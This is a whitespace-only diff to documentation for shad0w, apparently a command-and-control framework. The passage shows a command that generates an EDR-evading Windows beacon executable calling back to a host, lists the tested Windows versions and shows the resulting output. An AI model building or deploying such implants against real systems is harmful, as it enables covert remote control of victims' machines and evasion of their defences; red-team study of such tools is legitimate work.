@@ -169,11 +169,11 @@ Below is an example of generating a secure staged beacon in EXE format.
 ```
 shad0w beacon -p x64/windows/secure -H 192.168.1.5 -f exe -o beacon.exe
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
-make the payload a lot more resistant to EDR products, but can also make it more unstable.                                                              
-It has been tested on:                                                                                                                                  
-    x64 Windows 8.1, x64 Windows 10 (Pro & Enterprise)                                                                                                  
-    x64 Windows Server 2019                                                                                                                             
-It may work on other systems as well.                                                                                                                   
+make the payload a lot more resistant to EDR products, but can also make it more unstable.
+It has been tested on:
+    x64 Windows 8.1, x64 Windows 10 (Pro & Enterprise)
+    x64 Windows Server 2019
+It may work on other systems as well.
 
 [+] Created beacon.exe (340992 bytes)
 ```
